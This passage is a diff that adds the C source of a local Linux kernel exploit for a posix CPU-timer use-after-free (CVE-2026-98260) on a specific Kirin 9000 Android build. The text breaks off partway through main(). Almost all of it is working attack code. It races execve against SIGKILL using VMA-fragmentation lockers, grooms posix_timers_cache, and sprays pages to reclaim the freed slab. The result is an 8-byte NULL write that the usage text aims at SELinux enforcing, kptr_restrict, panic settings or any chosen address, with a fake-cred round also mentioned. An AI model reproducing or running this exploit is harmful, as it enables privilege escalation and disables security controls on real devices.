@@ -1,0 +1,985 @@
+/*
+ * NOP-AN00 (Kirin 9000, 5.10.43) — CVE-2026-98260 UAF -> 8-byte NULL write.
+ *
+ * Why this file exists
+ * --------------------
+ * The 43499 route (futex-PI stale waiter -> rt_mutex_adjust_prio_chain ->
+ * rb_erase) is fatal on this build: every configuration that actually runs the
+ * chain panics, and the erase happens inside rt_mutex_adjust_prio_chain(), which
+ * this vendor kernel patched (CONFIG_HW_FUTEX_PI).
+ *
+ * 98260 gives the *same* primitive shape (an rb_erase() on attacker-influenced
+ * memory) but the erase runs from release_task() -> __exit_signal() ->
+ * posix_cpu_timers_exit() -> cleanup_timerqueue() -> timerqueue_del(), i.e. in
+ * the *reaper's* context, with timing we fully control.  Nothing on that path
+ * touches rt_mutex code.
+ *
+ * Primitive derivation (verified against the vendor 5.10.43 source + the
+ * on-device disassembly of timerqueue_del @0xffffffc010b065f8):
+ *
+ *   while ((node = head->rb_leftmost)) {        cleanup_timerqueue()
+ *       timerqueue_del(head, node):
+ *           if (node->pc == node) WARN_ON_ONCE
+ *           if (head->rb_leftmost == node)  head->rb_leftmost = rb_next(node)
+ *           rb_erase(node, head)
+ *           node->pc = node                     RB_CLEAR_NODE
+ *       ((struct cpu_timer *)node)->head = NULL;   // node + 0x20
+ *   }
+ *
+ *   rb_erase() with node->rb_left = T (non-NULL) and node->rb_right = NULL
+ *   takes the "still case 1, child is rb_left" arm:
+ *       T->__rb_parent_color = node->pc;   <-- *** (u64 *)T = node->pc ***
+ *       __rb_change_child(node, T, pc & ~3, head)
+ *
+ *   With node->pc == 0 the write is a plain 8-byte NULL and rb_next() returns
+ *   NULL (parent NULL), so the cleanup loop terminates after one iteration and
+ *   the only side effect is head->rb_node = T inside the dying task_struct.
+ *
+ * So the fake node needs exactly three qwords:
+ *       node + 0x00 = 0      (pc, red, parent NULL)
+ *       node + 0x08 = 0      (rb_right)
+ *       node + 0x10 = T      (rb_left = the write target)
+ *
+ * Geometry, measured on this device (/proc/slabinfo is world readable here):
+ *   posix_timers_cache  objsize 280 (0x118)  objperslab 29  pagesperslab 2
+ *   -> order-1 slab (8 KiB), stride 0x118, objects at slab_base + k*0x118
+ *   struct k_itimer: it.cpu.node @0x78, cpu_timer.head @0x98, firing @0xb8
+ *      (posix_cpu_timer_create: add x10,x0,#0x78 ; str x10,[x0,#0x78]
+ *                               str x8,[x0,#0xa0]  ; ldr w8,[x19,#0xb8])
+ *
+ * SLAB_FREELIST_RANDOM is on, so we must not assume *which* of the 29 slots the
+ * victim occupies.  The payload therefore places T at *every* slot's rb_left
+ * position (29 qwords), and because a stale node can only ever sit on one of
+ * those grid positions, a single 4 KiB page is correct for either half of the
+ * slab.  The three grid fields never collide with each other (checked: 280d is
+ * never 8 or 16 mod 4096 for d in 0..28), so the pattern is unambiguous.
+ *
+ * Conversely a *wrong* guess is harmless: a node that lands on zeros sees
+ * pc == 0, rb_right == 0, rb_left == 0 -> parent NULL -> "head->rb_node = 0"
+ * and rb_next() returns NULL, i.e. no crash and no write.  Miss == no-op.
+ *
+ * Reclaim: the victim k_itimer is freed through call_rcu(), so we wait out a
+ * grace period, then drain posix_timers_cache (free our prefill, churn
+ * alloc/free) so the now-empty order-1 slab is handed back to the buddy
+ * allocator, then spray anon pages carrying the payload, and only then reap the
+ * held zombie.  reap -> release_task(victim) -> the write fires.
+ *
+ * The victim must be a *zombie we hold*: the exec'ing non-leader becomes the
+ * group leader after de_thread() (exchange_tids), so on the failed exec it hits
+ * "autoreap = thread_group_empty() && do_notify_parent()" -> the parent decides,
+ * and as long as we do not reap it the stale node is untouched.
+ *
+ * usage:
+ *   ./t98260 --slide 0x22afc80000 --target bootid          # oracle round
+ *   ./t98260 --slide 0x... --target panic --rounds 8
+ *   ./t98260 --slide 0x... --target addr:0xffffffc0...     # explicit
+ *   ./t98260 --slide 0x... --target node:cred              # fake-cred round
+ *
+ * NOTE: every "target" round performs ONE 8-byte write and is destructive to
+ * the posix_timers_cache state; run one target per invocation.
+ */
+#define _GNU_SOURCE
+#include <errno.h>
+#include <fcntl.h>
+#include <linux/wait.h>
+#include <pthread.h>
+#include <sched.h>
+#include <signal.h>
+#include <stdarg.h>
+#include <stdatomic.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sys/ioctl.h>
+#include <sys/mman.h>
+#include <sys/prctl.h>
+#include <sys/resource.h>
+#include <sys/syscall.h>
+#include <sys/time.h>
+#include <sys/types.h>
+#include <sys/wait.h>
+#include <time.h>
+#include <unistd.h>
+
+#include "targets.h"
+
+#define PAGE 4096UL
+#define SLAB_PAGES 2UL                 /* order-1 */
+#define TIMER_OBJS_PER_SLAB 29
+#define TIMER_STRIDE 0x118UL
+#define TIMER_NODE_OFF 0x78UL
+#define CPU_TIMER_HEAD_REL 0x20UL
+
+#define HAMMER_STACK (256 * 1024)
+#define VMA_COUNT 40000
+#define LOCKERS 2
+#define SPRAY_PAGES 6144
+#define PREFILL_MAX 3000
+#define CHURN 1024
+
+/* the exec window we must land in is a few microseconds wide, so the lockers
+ * have to hold mmap_write_lock almost permanently: mprotect() over a
+ * VMA-fragmented range is O(#VMAs) *inside* the write lock.  40k VMAs give a
+ * millisecond-scale hold, which is what turns the race from ~1% into ~100%. */
+static int g_vma_count = VMA_COUNT;
+
+static unsigned long long g_slide;
+static int g_verbose = 1;
+
+/* ---------------- logging ---------------- */
+static void logf_(const char *fmt, ...)
+{
+    struct timespec ts;
+    va_list ap;
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    fprintf(stderr, "[%3ld.%03ld] ", (long)ts.tv_sec, ts.tv_nsec / 1000000);
+    va_start(ap, fmt);
+    vfprintf(stderr, fmt, ap);
+    va_end(ap);
+    fflush(stderr);
+}
+
+/* ---------------- shared trigger state ---------------- */
+static volatile int *g_stop;
+static int g_hammer_stop_fd = -1;
+
+struct child_ctx {
+    int c2p;   /* child -> parent */
+    int p2c;   /* parent -> child */
+};
+
+static volatile int *g_ham;          /* shared page: survives fork */
+#define g_ham_stop (*g_ham)
+
+/* Lockers: spin mprotect() over a VMA-fragmented range.  mprotect takes
+ * mmap_write_lock, which is what exec_mmap()'s mmap_read_lock_killable() must
+ * contend with so that SIGKILL makes it return -EINTR. */
+static void *g_frag;
+static size_t g_frag_len;
+
+static void pin_cpu(int cpu)
+{
+    cpu_set_t set;
+    CPU_ZERO(&set);
+    CPU_SET(cpu % 8, &set);
+    sched_setaffinity(0, sizeof(set), &set);
+}
+
+static void unpin_cpu(void)
+{
+    cpu_set_t set;
+    CPU_ZERO(&set);
+    for (int i = 0; i < 8; i++)
+        CPU_SET(i, &set);
+    sched_setaffinity(0, sizeof(set), &set);
+}
+
+static int g_locker_idx;
+
+static int locker_fn(void *arg)
+{
+    int prot = PROT_NONE;
+    int idx = __sync_fetch_and_add(&g_locker_idx, 1);
+    (void)arg;
+    prctl(PR_SET_PDEATHSIG, SIGKILL);
+    pin_cpu(idx ? 3 : 1);
+    {
+        struct timespec t0, t1;
+        long rc;
+        clock_gettime(CLOCK_MONOTONIC, &t0);
+        rc = syscall(SYS_mprotect, g_frag, g_frag_len, PROT_NONE);
+        clock_gettime(CLOCK_MONOTONIC, &t1);
+        logf_("  [locker%d] mprotect(%zu)=%ld errno=%d in %ldus\n", idx,
+              g_frag_len, rc, rc < 0 ? errno : 0,
+              (long)((t1.tv_sec - t0.tv_sec) * 1000000 +
+                     (t1.tv_nsec - t0.tv_nsec) / 1000));
+        prot = PROT_READ;
+    }
+    while (!g_ham_stop) {
+        syscall(SYS_mprotect, g_frag, g_frag_len, prot);
+        prot = (prot == PROT_NONE) ? PROT_READ : PROT_NONE;
+    }
+    _exit(0);
+}
+
+static int hammer_fn(void *arg)
+{
+    (void)arg;
+    prctl(PR_SET_PDEATHSIG, SIGKILL);
+    pin_cpu(4);
+    while (!g_ham_stop) {
+        void *p = mmap(NULL, 64 * 1024, PROT_READ | PROT_WRITE,
+                       MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+        if (p != MAP_FAILED) {
+            mprotect(p, 64 * 1024, PROT_READ);
+            munmap(p, 64 * 1024);
+        }
+    }
+    _exit(0);
+}
+
+static int spawn_vm_helper(int (*fn)(void *))
+{
+    void *st = mmap(NULL, HAMMER_STACK, PROT_READ | PROT_WRITE,
+                    MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (st == MAP_FAILED)
+        return -1;
+    int p = clone(fn, (char *)st + HAMMER_STACK, CLONE_VM | SIGCHLD, NULL);
+    if (p < 0)
+        munmap(st, HAMMER_STACK);
+    return p;
+}
+
+static int open_fragmented_range(unsigned long npages)
+{
+    size_t len = npages * PAGE;
+    int fd = (int)syscall(SYS_memfd_create, "vma-page", 1);
+    void *base;
+    unsigned long i;
+
+    if (fd < 0 || ftruncate(fd, PAGE))
+        return -1;
+    base = mmap(NULL, len, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (base == MAP_FAILED) {
+        close(fd);
+        return -1;
+    }
+    for (i = 0; i < npages; i++) {
+        void *want = (char *)base + i * PAGE;
+        if (mmap(want, PAGE, PROT_READ, MAP_SHARED | MAP_FIXED, fd, 0) != want)
+            break;
+    }
+    close(fd);
+    /* the untouched tail stays as one big PROT_NONE VMA: drop it */
+    if (i < npages)
+        munmap((char *)base + i * PAGE, (npages - i) * PAGE);
+    g_frag = base;
+    g_frag_len = i * PAGE;
+    return (int)i;
+}
+
+/* ---------------- the exec'ing thread ---------------- */
+static int g_etid_seen;
+static pid_t g_etid;
+static int g_fd_to_parent = -1;
+static int g_fd_from_parent = -1;
+
+static void write_all(int fd, const void *b, size_t n)
+{
+    const char *p = b;
+    while (n) {
+        ssize_t w = write(fd, p, n);
+        if (w <= 0) {
+            if (errno == EINTR)
+                continue;
+            _exit(2);
+        }
+        p += w;
+        n -= (size_t)w;
+    }
+}
+
+static int read_all(int fd, void *b, size_t n)
+{
+    char *p = b;
+    while (n) {
+        ssize_t r = read(fd, p, n);
+        if (r <= 0) {
+            if (r < 0 && errno == EINTR)
+                continue;
+            return -1;
+        }
+        p += r;
+        n -= (size_t)r;
+    }
+    return 0;
+}
+
+static void *exec_thread_fn(void *arg)
+{
+    timer_t t;
+    struct sigevent ev;
+    struct itimerspec its;
+    char c;
+    (void)arg;
+
+    pin_cpu(5);
+    /* Report our tid first: the parent needs it to poll tgkill() for the
+     * de_thread() exchange.  Then wait for 'P' -- the parent allocates the
+     * prefill batch *now*, so the victim k_itimer below is served from a slab
+     * that is entirely ours (and therefore can become empty later). */
+    g_etid = (pid_t)syscall(SYS_gettid);
+    write_all(g_fd_to_parent, &g_etid, sizeof(g_etid));
+
+    if (read_all(g_fd_from_parent, &c, 1) != 0 || c != 'P')
+        _exit(0);
+
+    memset(&ev, 0, sizeof(ev));
+    ev.sigev_notify = SIGEV_NONE;
+    if (timer_create(CLOCK_THREAD_CPUTIME_ID, &ev, &t) != 0)
+        logf_("  [!] timer_create failed: %d\n", errno);
+    memset(&its, 0, sizeof(its));
+    /* 200 ms of *own* CPU time: armed, never expires during the attack. */
+    its.it_value.tv_nsec = 200 * 1000 * 1000;
+    if (timer_settime(t, 0, &its, NULL) != 0)
+        logf_("  [!] timer_settime failed: %d\n", errno);
+
+    c = 'T';
+    write_all(g_fd_to_parent, &c, 1);
+
+    if (read_all(g_fd_from_parent, &c, 1) != 0)
+        _exit(0);
+
+    {
+        char *const argv[] = { (char *)"t98260", (char *)"--execed", NULL };
+        execve("/proc/self/exe", argv, NULL);
+        /* reaching here means execve returned: it failed *before* the
+         * unkillable point, so there is no stale node this round */
+        logf_("  [!] execve returned: %d (%s)\n", errno, strerror(errno));
+        write_all(g_fd_to_parent, "E", 1);
+    }
+    _exit(0);
+}
+
+static void child_main(void)
+{
+    void *stack = malloc(HAMMER_STACK);
+    pthread_t th;
+    char c;
+    int n;
+
+    if (!stack)
+        _exit(2);
+
+    /* fragmented VMA range for the lockers (shared with them via CLONE_VM) */
+    n = open_fragmented_range((unsigned long)g_vma_count);
+    if (n < 256)
+        n = -1;
+    /* first message on the pipe: achieved VMA count (-1 = setup failed) */
+    write_all(g_fd_to_parent, &n, sizeof(n));
+    if (n < 0)
+        _exit(2);
+
+    g_ham_stop = 0;
+    for (int i = 0; i < LOCKERS; i++)
+        if (spawn_vm_helper(locker_fn) < 0)
+            _exit(2);
+    if (spawn_vm_helper(hammer_fn) < 0)
+        _exit(2);
+
+    if (pthread_create(&th, NULL, exec_thread_fn, NULL) != 0)
+        _exit(2);
+
+    for (;;)
+        pause();
+}
+
+/* ---------------- killer (parent side) ---------------- */
+static pid_t g_target_tgid;
+static pthread_t g_killer_th;
+static int g_killer_run;
+static volatile int g_killed;
+static int g_kill_delay_us;
+static volatile int g_killer_deadline;
+
+static void *killer_fn(void *arg)
+{
+    unsigned spin = 0;
+    (void)arg;
+    pin_cpu(2);
+    /* Wait until the per-thread CPU timer's owning PID has been exchanged away
+     * by de_thread(): after exchange_tids() + release_task(leader) the old tid
+     * stops resolving, and the exec is at/after exec_mmap()->mmap_read_lock_killable().
+     * Only then does the SIGKILL turn into -EINTR instead of killing a
+     * pre-de_thread thread. */
+    for (;;) {
+        if (!g_killer_run)
+            return NULL;
+        if (syscall(SYS_tgkill, g_target_tgid, g_etid, 0) < 0 && errno == ESRCH)
+            break;
+        if (++spin > 20000000u) {
+            g_killer_deadline = 1;
+            break;
+        }
+#ifdef __aarch64__
+        __asm__ __volatile__("yield" ::: "memory");
+#else
+        sched_yield();
+#endif
+    }
+    if (g_kill_delay_us > 0)
+        usleep((useconds_t)g_kill_delay_us);
+    syscall(SYS_tgkill, g_target_tgid, g_target_tgid, SIGKILL);
+    g_killed = 1;
+    return NULL;
+}
+
+/* ---------------- posix_timers_cache shaping ---------------- */
+/* /proc/slabinfo is world-readable on this device, which gives us a direct
+ * observation of whether the drain really returned the order-1 slab to the
+ * buddy allocator (num_objs drops) and whether the spray re-grew the cache
+ * (which would mean a fresh slab stole our page). */
+static void dump_slab(const char *tag)
+{
+    FILE *f = fopen("/proc/slabinfo", "r");
+    char line[512];
+    if (!f) {
+        logf_("  slab[%s]: unreadable\n", tag);
+        return;
+    }
+    while (fgets(line, sizeof(line), f)) {
+        if (!strncmp(line, "posix_timers_cache", 18)) {
+            unsigned a = 0, n = 0, sz = 0, ops = 0, pps = 0, as = 0, ns = 0;
+            if (sscanf(line, "%*s %u %u %u %u %u : tunables %*u %*u %*u "
+                             ": slabdata %u %u", &a, &n, &sz, &ops, &pps,
+                       &as, &ns) == 7)
+                logf_("  slab[%s]: active=%u objs=%u objsize=%u/slab=%u "
+                      "pages=%u slabs=%u\n", tag, a, n, sz, ops, pps, ns);
+            else
+                logf_("  slab[%s]: %s", tag, line);
+            break;
+        }
+    }
+    fclose(f);
+}
+
+static timer_t g_prefill[PREFILL_MAX];
+static int g_prefill_n;
+
+/* The victim k_itimer is allocated by the exec thread, which is pinned to
+ * CPU 5, and SLUB serves that allocation from CPU 5's *active slab*.  Our
+ * prefill therefore has to fill that same slab, otherwise the victim lands in a
+ * slab shared with other processes' timers and can never become empty (and
+ * therefore never be returned to the buddy allocator). */
+struct prefill_arg { int n; };
+
+static void *prefill_thread(void *arg)
+{
+    struct sigevent ev;
+    struct prefill_arg *pa = arg;
+    int i;
+
+    pin_cpu(5);
+    memset(&ev, 0, sizeof(ev));
+    ev.sigev_notify = SIGEV_NONE;
+    for (i = 0; i < pa->n; i++)
+        if (timer_create(CLOCK_MONOTONIC, &ev, &g_prefill[i]) != 0)
+            break;
+    g_prefill_n = i;
+    return NULL;
+}
+
+static int prefill_on_cpu5(int n)
+{
+    pthread_t th;
+    struct prefill_arg pa;
+    if (n > PREFILL_MAX)
+        n = PREFILL_MAX;
+    pa.n = n;
+    g_prefill_n = 0;
+    if (pthread_create(&th, NULL, prefill_thread, &pa) != 0)
+        return 0;
+    pthread_join(th, NULL);
+    return g_prefill_n;
+}
+
+static int prefill_timers(int n)
+{
+    struct sigevent ev;
+    int i;
+
+    if (n > PREFILL_MAX)
+        n = PREFILL_MAX;
+    memset(&ev, 0, sizeof(ev));
+    ev.sigev_notify = SIGEV_NONE;
+    for (i = 0; i < n; i++)
+        if (timer_create(CLOCK_MONOTONIC, &ev, &g_prefill[i]) != 0)
+            break;
+    g_prefill_n = i;
+    return i;
+}
+
+static void free_prefill(void)
+{
+    for (int i = 0; i < g_prefill_n; i++)
+        timer_delete(g_prefill[i]);
+    g_prefill_n = 0;
+}
+
+/* Freeing everything and then churning empties SLUB's partial list so the next
+ * slab that becomes empty is returned to the buddy allocator instead of being
+ * parked on the partial list. */
+/* The victim's slab is CPU 5's *active* slab when it becomes empty, and SLUB
+ * never discards an active slab -- it just keeps it around.  Filling it and then
+ * pushing past it makes SLUB deactivate it (it goes to the full list), so the
+ * subsequent free empties a non-active slab, which __slab_free() hands straight
+ * to the buddy allocator (nr_partial is far above min_partial by then). */
+static void *refill_free_thread(void *arg)
+{
+    static timer_t tmp[4 * TIMER_OBJS_PER_SLAB];
+    struct sigevent ev;
+    int n = (int)(long)arg;
+    int i;
+
+    pin_cpu(5);
+    memset(&ev, 0, sizeof(ev));
+    ev.sigev_notify = SIGEV_NONE;
+    for (i = 0; i < n; i++)
+        if (timer_create(CLOCK_MONOTONIC, &ev, &tmp[i]) != 0)
+            break;
+    for (int j = 0; j < i; j++)
+        timer_delete(tmp[j]);
+    return NULL;
+}
+
+static void refill_free_on_cpu5(int n)
+{
+    pthread_t th;
+    if (n > 4 * TIMER_OBJS_PER_SLAB)
+        n = 4 * TIMER_OBJS_PER_SLAB;
+    if (pthread_create(&th, NULL, refill_free_thread, (void *)(long)n) == 0)
+        pthread_join(th, NULL);
+}
+
+static void churn_timers(int n)
+{
+    struct sigevent ev;
+    static timer_t tmp[CHURN];
+    int i;
+
+    if (n > CHURN)
+        n = CHURN;
+    memset(&ev, 0, sizeof(ev));
+    ev.sigev_notify = SIGEV_NONE;
+    for (i = 0; i < n; i++)
+        if (timer_create(CLOCK_MONOTONIC, &ev, &tmp[i]) != 0)
+            break;
+    for (int j = 0; j < i; j++)
+        timer_delete(tmp[j]);
+}
+
+/* ---------------- payload ---------------- */
+/* The stale node's three qwords decide the primitive:
+ *   node+0x00 (pc)       = 0   -> red, parent NULL, no WARN_ON_ONCE, rb_next()
+ *                                 returns NULL so the cleanup loop stops
+ *   node+0x08 (rb_right) = 0   -> takes the "child is rb_left" erase arm
+ *   node+0x10 (rb_left)  = T   -> what rb_erase() dereferences: it performs
+ *                                 *(u64 *)T = pc, i.e. an 8-byte NULL write
+ * The payload is all zero except T at *every* slot's rb_left position, so it is
+ * correct for any of the 29 slots and for either 4 KiB half of the slab
+ * (SLAB_FREELIST_RANDOM makes slot choice unpredictable; see
+ * work/timer-98260/payload_model.py for the exhaustive replay). */
+static void build_payload(unsigned char *buf, size_t len, uint64_t target)
+{
+    memset(buf, 0, len);
+    for (int k = 0; k < TIMER_OBJS_PER_SLAB; k++) {
+        size_t node = TIMER_NODE_OFF + (size_t)k * TIMER_STRIDE;
+        size_t q = (node + 0x10) & (PAGE - 1);      /* rb_left within the 4K page */
+        if (q + 8 <= len)
+            memcpy(buf + q, &target, 8);
+    }
+}
+
+static int g_spray_n;
+
+#define SPRAY_MAX_SLOTS 65536
+static unsigned char *g_spray_slots[SPRAY_MAX_SLOTS];
+
+/* Appends `npages` fresh anonymous pages carrying the payload.  Called several
+ * times per round: the victim slab can return to the buddy allocator at an
+ * unpredictable moment (it depends on when k_itimer_rcu_free() runs relative to
+ * our drain), so we keep offering pages instead of spraying once. */
+static int spray_pages(uint64_t target, int npages)
+{
+    unsigned char *payload = malloc(PAGE);
+
+    if (!payload)
+        return 0;
+    build_payload(payload, PAGE, target);
+
+    for (int i = 0; i < npages && g_spray_n < SPRAY_MAX_SLOTS; i++) {
+        unsigned char *p = mmap(NULL, PAGE, PROT_READ | PROT_WRITE,
+                                MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+        if (p == MAP_FAILED)
+            break;
+        memcpy(p, payload, PAGE);
+        g_spray_slots[g_spray_n++] = p;
+    }
+    free(payload);
+    return g_spray_n;
+}
+
+static void free_spray(void)
+{
+    for (int i = 0; i < g_spray_n; i++)
+        munmap(g_spray_slots[i], PAGE);
+    g_spray_n = 0;
+}
+
+/* ---------------- oracle ---------------- */
+static void read_bootid(char *out, size_t n)
+{
+    int fd = open("/proc/sys/kernel/random/boot_id", O_RDONLY);
+    ssize_t r;
+    out[0] = 0;
+    if (fd < 0)
+        return;
+    r = read(fd, out, n - 1);
+    if (r > 0)
+        out[r] = 0;
+    close(fd);
+}
+
+/* ---------------- one round ---------------- */
+struct round_cfg {
+    uint64_t target;   /* address the payload points rb_erase() at */
+    uint64_t value;    /* unused: the written value is node->pc, always 0 here */
+    int prefill;
+    int spray;
+    int rcu_wait_ms;
+    int keep_zombie_on_miss;
+    int dry;           /* trigger only: no drain, no spray, no reclaim window */
+    int norefill;      /* skip the slab-deactivation burst */
+    int refill;        /* objects in the deactivation burst */
+    int stages;        /* spray stages (interleaved with stage_ms sleeps) */
+    int stage_ms;
+};
+
+/* returns 1 = write performed, 0 = trigger missed (retryable), -1 = fatal */
+static int run_round(const struct round_cfg *cfg, int idx)
+{
+    int c2p[2], p2c[2];
+    pid_t c;
+    pid_t hpid = -1;
+    char tag = 0;
+    siginfo_t si;
+    int st;
+
+    if (pipe(c2p) || pipe(p2c))
+        return -1;
+    c = fork();
+    if (c < 0)
+        return -1;
+    if (c == 0) {
+        close(c2p[0]);
+        close(p2c[1]);
+        g_fd_to_parent = c2p[1];
+        g_fd_from_parent = p2c[0];
+        prctl(PR_SET_PDEATHSIG, SIGKILL);
+        child_main();
+        _exit(0);
+    }
+    close(c2p[1]);
+    close(p2c[0]);
+
+    g_target_tgid = c;
+    g_etid = 0;
+    g_killed = 0;
+
+    {
+        int nvma = -1;
+
+        if (read_all(c2p[0], &nvma, sizeof(nvma)) != 0 || nvma < 0) {
+            logf_("round%d: child VMA setup failed (%d)\n", idx, nvma);
+            kill(c, SIGKILL);
+            waitpid(c, NULL, 0);
+            close(c2p[0]);
+            close(p2c[1]);
+            return 0;
+        }
+        /* the child is parked right before timer_create(): fill the cache now
+         * so the victim lands in a slab made only of our objects */
+        prefill_on_cpu5(cfg->prefill);
+
+        if (read_all(c2p[0], &g_etid, sizeof(g_etid)) != 0 || g_etid <= 0) {
+            logf_("round%d: no etid from child\n", idx);
+            kill(c, SIGKILL);
+            waitpid(c, NULL, 0);
+            close(c2p[0]);
+            close(p2c[1]);
+            return 0;
+        }
+        /* let the child arm its per-thread CPU timer */
+        tag = 'P';
+        write_all(p2c[1], &tag, 1);
+        if (read_all(c2p[0], &tag, 1) != 0 || tag != 'T') {
+            logf_("round%d: child did not arm the timer (tag=%d, vma=%d, etid=%d)\n",
+                  idx, tag, nvma, g_etid);
+            kill(c, SIGKILL);
+            waitpid(c, NULL, 0);
+            close(c2p[0]);
+            close(p2c[1]);
+            return 0;
+        }
+        if (idx == 0)
+            logf_("round%d: %d VMAs fragmented, etid=%d, helpers up\n", idx, nvma,
+                  g_etid);
+    }
+
+    g_killer_run = 1;
+    if (pthread_create(&g_killer_th, NULL, killer_fn, NULL) != 0)
+        return -1;
+
+    /* release B into execve() */
+    tag = 'G';
+    write_all(p2c[1], &tag, 1);
+
+    /* wait for the zombie *without* reaping it: release_task() must not run
+     * before the reclaim is in place. */
+    memset(&si, 0, sizeof(si));
+    for (;;) {
+        if (waitid(P_PID, (id_t)c, &si, WEXITED | WNOWAIT) == 0)
+            break;
+        if (errno != EINTR)
+            break;
+    }
+
+    g_killer_run = 0;
+    pthread_join(g_killer_th, NULL);
+    g_ham_stop = 1;   /* shared with the lockers/hammer of this round */
+
+    if (si.si_code != CLD_KILLED) {
+        /* exec went through (CLD_EXITED) or died some other way: no stale node */
+        logf_("round%d: no stale node (code=%d status=%d)\n", idx, si.si_code,
+              si.si_status);
+        waitpid(c, &st, 0);
+        close(c2p[0]);
+        close(p2c[1]);
+        return 0;
+    }
+
+    {
+        char e = 0;
+        int fl = fcntl(c2p[0], F_GETFL, 0);
+        fcntl(c2p[0], F_SETFL, fl | O_NONBLOCK);
+        if (read(c2p[0], &e, 1) == 1 && e == 'E') {
+            logf_("round%d: execve failed before de_thread -> no stale node\n",
+                  idx);
+            waitpid(c, &st, 0);
+            close(c2p[0]);
+            close(p2c[1]);
+            return 0;
+        }
+        fcntl(c2p[0], F_SETFL, fl);
+    }
+
+    logf_("round%d: zombie held (killed), draining + spraying\n", idx);
+
+    if (cfg->dry) {
+        /* Trigger validation only.  Reaping here is safe *because* the page was
+         * never released: the stale node still sits in a live slab, so the
+         * erase is the harmless pc==1 / parent==NULL path. */
+        waitpid(c, &st, 0);
+        logf_("round%d: dry reap done (no drain, no spray)\n", idx);
+        close(c2p[0]);
+        close(p2c[1]);
+        return 0;
+    }
+
+    if (g_verbose)
+        dump_slab("zombie");
+
+    /* The victim slab only reaches the buddy allocator once *both* hold:
+     *   - k_itimer_rcu_free() has run (call_rcu from exit_itimers/do_exit), and
+     *   - every other object of that slab (our prefill) is freed.
+     * The relative order of those two events is not deterministic, and SLUB
+     * only discards a slab whose inuse drops to 0 *during a free*.  So: free,
+     * wait, spray, wait, spray... and only then reap. */
+    /* Everything below runs on the victim's CPU: the k_itimer frees are
+     * RCU-deferred, so the order-1 slab drops to the buddy/pcp lists at an
+     * unpredictable moment -- and pcp pages are per-CPU, so freeing and
+     * faulting on the same CPU is what lets our faults actually take it. */
+    pin_cpu(5);
+
+    free_prefill();
+    if (g_verbose)
+        dump_slab("after-drain");
+
+    if (!cfg->norefill) {
+        refill_free_on_cpu5(cfg->refill);
+        if (g_verbose)
+            dump_slab("after-refill");
+    }
+
+    /* continuous spray: any page the allocator releases during this window is
+     * very likely to be handed straight back to the next fault */
+    int n = 0, per = cfg->spray / (cfg->stages ? cfg->stages : 1);
+    if (per < 1)
+        per = 1;
+    for (int stage = 0; stage < cfg->stages; stage++) {
+        n = spray_pages(cfg->target, per);
+        usleep((useconds_t)cfg->stage_ms * 1000);
+    }
+    usleep((useconds_t)cfg->rcu_wait_ms * 1000);
+    n = spray_pages(cfg->target, per);
+    logf_("round%d: sprayed %d pages total\n", idx, n);
+    if (g_verbose)
+        dump_slab("after-spray");
+
+    /* 4. release_task(victim) -> cleanup_timerqueue() -> rb_erase() */
+    waitpid(c, &st, 0);
+    logf_("round%d: reaped, write fired\n", idx);
+
+    close(c2p[0]);
+    close(p2c[1]);
+    return 1;
+}
+
+/* ---------------- main ---------------- */
+static void usage(void)
+{
+    fprintf(stderr,
+        "t98260 --slide HEX --target WHAT [options]\n"
+        "  --target bootid            zero sysctl_bootid[0..7]  (oracle)\n"
+        "  --target panic             zero panic_on_oops+panic_timeout\n"
+        "  --target kptr              zero kptr_restrict\n"
+        "  --target enforcing         zero selinux_state.enforcing word\n"
+        "  --target addr:0xADDR       zero that absolute address\n"
+        "  --rounds N     (default 6)\n"
+        "  --prefill N    (default 2048)\n"
+        "  --spray N      (default %d)\n"
+        "  --rcu MS       (default 25)\n"
+        "  --execed       (internal)\n", SPRAY_PAGES);
+}
+
+int main(int argc, char **argv)
+{
+    uint64_t target = 0;
+    struct round_cfg cfg;
+    int rounds = 6;
+    const char *tw = NULL;
+    char before[64], after[64];
+
+    cfg.target = 0;
+    cfg.value = 0;
+    cfg.prefill = 2048;
+    cfg.spray = SPRAY_PAGES;
+    cfg.rcu_wait_ms = 25;
+    cfg.keep_zombie_on_miss = 1;
+    cfg.dry = 0;
+    cfg.norefill = 0;
+    cfg.refill = 3 * TIMER_OBJS_PER_SLAB;
+    cfg.stages = 30;
+    cfg.stage_ms = 20;
+
+    if (argc > 1 && strcmp(argv[1], "--execed") == 0)
+        _exit(0);
+
+    for (int i = 1; i < argc; i++) {
+        if (!strcmp(argv[i], "--slide") && i + 1 < argc)
+            g_slide = strtoull(argv[++i], NULL, 0);
+        else if (!strncmp(argv[i], "--target", 8) && i + 1 < argc)
+            tw = argv[++i];
+        else if (!strcmp(argv[i], "--rounds") && i + 1 < argc)
+            rounds = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--prefill") && i + 1 < argc)
+            cfg.prefill = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--spray") && i + 1 < argc)
+            cfg.spray = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--rcu") && i + 1 < argc)
+            cfg.rcu_wait_ms = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--dry"))
+            cfg.dry = 1;
+        else if (!strcmp(argv[i], "--norefill"))
+            cfg.norefill = 1;
+        else if (!strcmp(argv[i], "--refill") && i + 1 < argc)
+            cfg.refill = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--stages") && i + 1 < argc)
+            cfg.stages = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--stage-ms") && i + 1 < argc)
+            cfg.stage_ms = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--gdelay") && i + 1 < argc)
+            g_kill_delay_us = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--vmavec") && i + 1 < argc)
+            g_vma_count = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--value") && i + 1 < argc)
+            cfg.value = strtoull(argv[++i], NULL, 0);
+        else if (!strcmp(argv[i], "-q"))
+            g_verbose = 0;
+        else {
+            usage();
+            return 2;
+        }
+    }
+
+    if (!g_slide) {
+        fprintf(stderr, "need --slide (solve it with _work/dev/perfips + "
+                        "_work/py/solve_slide4.py)\n");
+        return 2;
+    }
+
+    if (tw) {
+        if (!strcmp(tw, "bootid"))
